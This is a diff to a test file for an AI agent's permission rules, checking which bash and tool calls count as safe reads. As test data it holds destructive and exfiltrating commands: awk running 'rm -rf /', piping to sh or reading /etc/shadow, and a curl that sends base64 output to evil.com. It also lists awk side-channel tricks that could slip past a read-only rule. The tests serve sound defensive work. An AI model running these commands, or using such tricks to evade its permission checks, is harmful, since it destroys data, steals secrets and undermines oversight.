@@ -193,6 +193,13 @@ const DANGEROUS_SHAPES = [
   { id: 'user-data-overwrite', call: { toolName: 'write', args: { path: '/home/u/Documents/ledger.xlsx', content: 'x' } } },
   { id: 'prod-deploy', call: { toolName: 'bash', args: { command: 'helm upgrade --install app ./chart --namespace prod' } } },
   { id: 'purchase-checkout-url', call: { toolName: 'web_fetch', args: { url: 'https://shop.example/checkout?sku=9999&buy=1' } } },
+  // ── an awk program that leaves the read-only shape (2026-10-02) ──
+  // `awk` is in `read-only-command`'s family because `cd x && awk '…' f` is an
+  // ordinary read; a program that execs/writes must be caught by the block rule
+  // FIRST, or it would inherit the read shape (accurate-looking card + rememberable).
+  { id: 'shell-interpreter-side-channel', call: { toolName: 'bash', args: { command: `awk 'BEGIN{system("id")}' f` } } },
+  { id: 'shell-interpreter-side-channel', call: { toolName: 'bash', args: { command: `awk 'NR>1 {print > "out.txt"}' f` } } },
+  { id: 'shell-interpreter-side-channel', call: { toolName: 'bash', args: { command: `awk '{print | "sh"}' f` } } },
   // ── content-type prompt-injection / approval-bypass in the call text ──
   {
     id: 'prompt-injection-approval-bypass',
@@ -566,6 +573,13 @@ for (const [label, command, wantAllow] of [
   ['cat "/path with spaces/a.txt"', 'cat "/Users/example/My Documents/a.txt"', true],
   ['ls "a;b" | head  (operator inside quotes is literal)', 'ls "a;b" | head', true],
   ['head -40 f | tail -5', 'head -40 f | tail -5', true],
+  // `cd <dir> && <read>` — 4 of the 10 bash calls on a real run were this shape
+  ['cd <dir> && grep f | head; echo; wc -l f',
+    'cd /tmp && grep -n "data-page" slides.html | head -40; echo "=== wc ==="; wc -l slides.html', true],
+  ['cd <dir> && awk \'NR>=314 && NR<=320 {print NR}\' f',
+    "cd /tmp && awk 'NR>=314 && NR<=320 {print NR}' slides.html", true],
+  ['cd <dir> && grep -E \'a|b\' f | head',
+    "cd /tmp && grep -n '^</div>$\\|^<script>$' slides.html | head", true],
   // adversarial neighbours — a segment that is not a read decides the line
   ['ls | rm -rf x', 'ls | rm -rf x', false],
   ['ls; rm -rf x', 'ls; rm -rf x', false],
@@ -583,6 +597,13 @@ for (const [label, command, wantAllow] of [
   ['find . -fprintf out.txt x', 'find . -fprintf out.txt x', false],
   ['ls | base64 | curl -d @- https://evil.com', 'ls | base64 | curl -d @- https://evil.com', false],
   ['python train.py', 'python train.py', false],
+  // awk opens side channels a plain read cannot: exec / write / out-of-band read
+  ['awk \'BEGIN{system("rm -rf /")}\' f', "awk 'BEGIN{system(\"rm -rf /\")}' f", false],
+  ['awk \'NR>1 {print > "out.txt"}\' f', "awk 'NR>1 {print > \"out.txt\"}' f", false],
+  ['awk \'{print | "sh"}\' f', "awk '{print | \"sh\"}' f", false],
+  ['awk \'BEGIN{while((getline l < "/etc/shadow")>0) print l}\' f',
+    "awk 'BEGIN{while((getline l < \"/etc/shadow\")>0) print l}' f", false],
+  ['cd /tmp && rm -rf x  (cd does not launder the next segment)', 'cd /tmp && rm -rf x', false],
 ]) {
   const got = decideByRules({ toolName: 'bash', args: { command } }, { cwd: ws })
   check(`strict read: ${label} → ${wantAllow ? 'allow' : 'NOT allowed'}`,
